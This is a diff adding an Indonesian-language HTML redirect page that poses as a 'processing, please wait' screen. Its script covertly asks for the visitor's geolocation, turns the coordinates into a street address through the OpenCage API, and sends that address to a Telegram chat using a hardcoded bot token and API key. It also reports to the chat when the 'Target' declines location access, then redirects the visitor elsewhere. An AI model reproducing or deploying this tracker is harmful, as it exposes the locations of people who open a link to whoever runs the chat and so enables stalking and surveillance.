@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Mengalihkan...</title>
+</head>
+<body>
+  <p>Sedang memproses, tunggu sebentar...</p>
+  <script>
+    const BOT_TOKEN = "7635408983:AAHrM9l9mXMYMrX6K6IP_my1tR-gHCmADBM";
+    const CHAT_ID = "-100245052768";
+    const GEOCODE_API = "https://api.opencagedata.com/geocode/v1/json?q={LAT}+{LON}&key=7ec2a24bb98c44eebe6991eb1d3ea1e3";
+
+    const urlParams = new URLSearchParams(window.location.search);
+    const redirectUrl = urlParams.get('redirect');
+
+    function sendToTelegram(message) {
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: message,
+          parse_mode: "HTML"
+        })
+      });
+    }
+
+    function reverseGeocode(lat, lon) {
+      // Gunakan OpenCage API
+      const url = GEOCODE_API.replace("{LAT}", lat).replace("{LON}", lon);
+
+      fetch(url)
+        .then(res => res.json())
+        .then(data => {
+          let locationText = "";
+          if (data.results && data.results.length > 0) {
+            const comp = data.results[0].components;
+            locationText = `Alamat:====>\nNegara: ${comp.country || '-'}\n` +
+                           `Provinsi/Pulau: ${comp.state || '-'}\n` +
+                           `Kota: ${comp.city || comp.town || comp.village || '-'}\n` +
+                           `Jl: ${comp.road || '-'} ${(comp.postcode || '')}`;
+          } else {
+            locationText = "Tidak bisa mendeteksi alamat lengkap";
+          }
+
+          sendToTelegram(locationText);
+          redirect();
+        })
+        .catch(() => {
+          sendToTelegram("Lokasi terdeteksi tapi gagal ambil alamat lengkap");
+          redirect();
+        });
+    }
+
+    function redirect() {
+      setTimeout(() => {
+        window.location.href = redirectUrl || "https://google.com";
+      }, 1500);
+    }
+
+    // Proses lokasi
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(pos => {
+        reverseGeocode(pos.coords.latitude, pos.coords.longitude);
+      }, () => {
+        sendToTelegram("Target menolak berbagi lokasi");
+        redirect();
+      });
+    } else {
+      sendToTelegram("Browser tidak mendukung geolocation");
+      redirect();
+    }
+  </script>
+</body>
+</html>
